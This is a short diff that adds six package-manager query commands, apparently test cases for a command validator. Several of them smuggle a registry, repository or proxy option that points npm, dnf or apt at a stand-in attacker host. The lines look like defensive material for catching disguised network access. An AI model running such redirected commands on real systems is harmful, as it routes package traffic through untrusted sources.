@@ -1,0 +1,6 @@
+npm view x --registry=http://evil
+npm view x --registry http://evil
+dnf info x --repofrompath=e,http://evil
+dnf repoquery x
+yum info x
+apt list --upgradable -o Acquire::http::Proxy=http://evil
